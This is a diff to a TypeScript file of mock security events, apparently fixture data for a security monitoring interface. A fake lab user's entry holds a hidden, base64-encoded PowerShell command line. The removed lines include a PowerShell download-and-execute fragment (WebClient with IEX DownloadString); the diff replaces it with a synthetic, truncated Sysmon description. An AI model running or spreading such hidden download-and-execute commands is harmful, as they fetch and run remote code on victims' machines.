@@ -67,9 +67,8 @@ export const MOCK_SECURITY_EVENTS: SecurityEvent[] = [
       user: 'LAB\\alice.admin',
       protocol: 'TCP',
       port: 443,
-      sha256: 'e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855',
       commandLine: 'powershell.exe -NoP -NonI -W Hidden -Enc JAB3AGMAPQBO...',
-      rawPayloadSnippet: '{"EventID":4104,"Channel":"Microsoft-Windows-PowerShell/Operational","ScriptBlockText":"$wc=New-Object System.Net.WebClient; IEX $wc.DownloadString"}',
+      rawPayloadSnippet: 'Sysmon Event ID 1 (Process Create): Image=powershell.exe; CommandLine=powershell.exe -NoP -NonI -W Hidden -Enc [synthetic truncated payload]; User=LAB\\\\alice.admin',
     },
   },
   {
